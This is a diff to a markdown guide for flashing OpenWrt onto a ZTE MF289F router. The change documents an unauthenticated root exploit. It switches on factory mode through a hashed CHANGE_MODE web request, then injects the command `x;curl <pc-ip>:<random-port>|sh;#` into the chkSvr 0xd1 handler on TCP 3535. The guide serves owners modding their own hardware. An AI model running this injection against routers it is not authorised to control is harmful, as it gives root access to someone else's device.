@@ -67,7 +67,7 @@ Booting OpenWrt initramfs in Stage 1 avoids gluebi completely so OpenWrt's own u
 
 ## 4. Stage 1: boot OpenWrt initramfs via ubi0_0
 
-For serial recovery or other regional firmware variants, use the standard 3.3 V UART and TFTP procedure at [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
+For serial recovery or stock firmwares that lack the `CHANGE_MODE` / `chkSvr` path (or fail the MTD/Secure Boot checks), use the standard 3.3 V UART and TFTP procedure at [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
 
 ### Prerequisites
 
@@ -75,14 +75,15 @@ For serial recovery or other regional firmware variants, use the standard 3.3 V 
 - Completed, verified mtd0 to mtd19 backup with Secure Boot confirmed off, meaning 0xd00dfeed appears at offset 0x00 of the stock kernel; see [01-hardware-mtd-and-backup.md](01-hardware-mtd-and-backup.md).
 - Locally verified openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or 24.10.8 fallback).
 
-### Automatic stock root access on DE B08
+### Automatic stock root access (factory mode + chkSvr)
 
-The flasher and [scripts/mf289f_root.py](../scripts/mf289f_root.py) obtain root access automatically on stock Vodafone DE B08:
+Both `mf289f-flasher` and [scripts/mf289f_root.py](../scripts/mf289f_root.py) implement the two-step unauthenticated local root path discovered in stock ZTE MF289F userland (analyzed offline in Vodafone IT B01 and live-verified on Vodafone DE B08):
 
-1. A read-only 0xe6 request to TCP 3535 reads cr_version and requires exactly "CR_VDFDEMF289FV1.0.0B08" before any command is injected.
-2. The 0xd1 handler inserts its message unfiltered into `dd if=/dev/mtd6 of=/var/dump.bin bs=<message> count=1`. The payload starts with invalid `bs=x`, so dd aborts before opening flash or creating a dump file.
-3. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
-4. The downloaded temporary script runs the requested command as root and returns combined output with a random exit-status trailer over a short-lived HTTP listener. Binary size, MD5, and SHA-256 are checked. The listener closes afterward, and nothing is installed persistently on the router.
+1. **Auto-enabling factory mode (`CHANGE_MODE`):** `chkSvr` only listens on TCP 3535 while factory mode (`fac_mode=1`) is active. If TCP 3535 is closed because the router is in normal mode (`fac_mode=0`), the tool reads `wa_inner_version`, `cr_version`, and `RD` from `/goform/goform_get_cmd_process`, computes `AD = md5(md5(wa_inner_version + cr_version) + RD)`, and posts `isTest=false&goformId=CHANGE_MODE&change_mode=1&AD=<AD>` to `/goform/goform_set_cmd_process`. On the MF289F, this runs `mode_change 1` and starts `chkSvr` inside the running OS without rebooting; the tool then waits up to 6 seconds for TCP 3535 to open.
+2. **Non-blocking version read (`0xe6`):** A read-only `0xe6` request to TCP 3535 reads `cr_version`. Vodafone DE "CR_VDFDEMF289FV1.0.0B08" is live-verified; untested builds log a warning and let you decide whether to continue (`mf289f-flasher wizard` prompts for confirmation and the Web UI flags the build as untested), while all MTD, UBI, FIT, and Secure Boot checks remain enforced before any flash write.
+3. The 0xd1 handler inserts its message unfiltered into `dd if=/dev/mtd6 of=/var/dump.bin bs=<message> count=1`. The payload starts with invalid `bs=x`, so dd aborts before opening flash or creating a dump file.
+4. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
+5. The downloaded temporary script runs the requested command as root and returns combined output with a random exit-status trailer over a short-lived HTTP listener. Binary size, MD5, and SHA-256 are checked. The listener closes afterward, and nothing is installed persistently on the router.
 
 For Stage 1, the same root transport invokes the normal relay wrapper. It downloads the verified script and image into /tmp, checks both MD5 values again, and runs the flash script with output redirected to a local RAM log. A network or output-pipe failure therefore cannot interrupt the actual UBI write or rollback.
 
@@ -92,7 +93,7 @@ For Stage 1, the same root transport invokes the normal relay wrapper. It downlo
    ```bash
    md5sum openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
    ```
-2. Transfer [scripts/router_stage1_initramfs.sh](../scripts/router_stage1_initramfs.sh) and your verified initramfs image into `/tmp` on the router. Because stock Vodafone DE B08 has no SSH server and [scripts/mf289f_root.py](../scripts/mf289f_root.py) executes commands rather than pushing files directly, serve both files briefly over HTTP from your PC and pull them with `curl` on the router:
+2. Transfer [scripts/router_stage1_initramfs.sh](../scripts/router_stage1_initramfs.sh) and your verified initramfs image into `/tmp` on the router. Because stock MF289F firmware has no SSH server and [scripts/mf289f_root.py](../scripts/mf289f_root.py) executes commands rather than pushing files directly, serve both files briefly over HTTP from your PC and pull them with `curl` on the router:
    ```bash
    # In Terminal 1 on your PC (from a folder containing router_stage1_initramfs.sh and the .itb file):
    python3 -m http.server 8000 --bind <PC_LAN_IP>
